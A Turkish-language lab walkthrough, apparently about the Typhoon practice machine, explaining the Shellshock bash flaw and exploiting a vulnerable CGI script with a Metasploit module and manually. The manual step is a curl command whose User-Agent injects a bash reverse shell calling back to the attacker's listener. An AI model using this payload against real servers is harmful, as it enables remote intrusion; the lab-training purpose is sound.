@@ -1,0 +1,35 @@
+ShellShock açığını anlatmadan önce biraz araştırma yapalım 
+
+Shellshock (CVE-2014-6271)
+
+ShellShock açığı bash komutundaki temel bir mantık hatası yüzünden hiçbir şifre girilmeden sunucuya uzaktan erişim yetkisi vermesidir
+Bash, bir çevre değişkeninin değerinde () { :; }; ifadesini gördüğünde bunun bir fonksiyon değeri olduğunu anlar ve içeri alır ancak fonksiyon parantezi kapandıktan 
+sonra okumaması gerekirken okumaya devam ettiği için bu açık ortaya çıkmıştır örnek olarak; 
+
+env x='() { :; }; echo "Sistem Hacklendi"' bash -c "echo normal test"
+
+burda env den sonra boş fonksiyondan sonra okumaması lazım ama ekrana Sistem hacklendi yazısını yapıştırıyor kısaca mantığı bu şekilde
+
+
+şimdi typhoon makinasında shellshock olduğunu nereden anlayacaz bunun için nessus veya OpenVas araçları ile siteyi analiz ettiğinizde olabilecek güvenlik açıklarını 
+raporluyor bu raporların içinde shellshock geçiyor typhoon makinasında http://ip/cgi-bin/test.sh üzerinde shellshock zafiyeti olduğunu söylüyor
+
+sonrasında hemen msfconsole yazıp search shellshock yazıp sonuçlara bakıyorum 
+
+1 exploit/multi/http/apache_mod_cgi_bash_env_exec    2014-09-24       excellent  Yes    Apache mod_cgi Bash Environment Variable Code Injection (Shellshock)
+
+
+modülünü kullanacağız use 1 diyerek seçiyorum RHOSTS ve TARGETURI ayarlarını yapıyorum 
+
+RHOSTS --> ip 
+TARGETURI --> /cgi-bin/test.sh 
+
+bu ayarları yaptıktan sonra run diyip shelli alıyoruz
+
+
+bunu yaptıktan sonra bunu manuel olarakta yapabiliyoruz bunun için terminalde curl komutu ile yapacağız
+
+
+bunun için curl http://ip/cgi-bin -A "() { ignored;};/bin/bash -i >& /dev/tcp/ip(my)/port 0>&1" 
+
+şeklinde bir User Agnetınb içinden bir payload gönderiyoruz bundan önce netcat ile portta dinlemeyi almayı unutmayın.
